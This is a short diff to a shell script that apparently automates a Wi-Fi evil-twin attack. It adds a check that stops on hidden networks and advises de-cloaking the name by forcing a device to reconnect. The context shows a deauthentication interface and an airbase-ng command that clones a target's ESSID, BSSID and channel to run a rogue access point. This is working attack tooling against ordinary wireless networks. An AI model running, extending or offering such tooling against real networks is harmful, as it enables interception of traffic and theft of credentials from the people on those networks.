@@ -48,6 +48,9 @@ if [[ -n "$DEAUTH_IFACE" ]]; then
     log "Deauth interface: $DEAUTH_MON"
 fi
 
+[[ "$ESSID" == "<hidden>" ]] && die "cannot build an evil-twin for a hidden network without its name — \
+rerun and let the de-cloak step reveal it (reconnect a device so the name leaks), or use ./air-recover.sh which works by BSSID."
+
 log "Starting twin AP for '$ESSID' ($BSSID, ch $CHANNEL)..."
 sudo airbase-ng -e "$ESSID" -a "$BSSID" -c "$CHANNEL" -Z "$AIRBASE_ENC" "$MON_IFACE" >/dev/null 2>&1 &
 PIDS+=("$!")
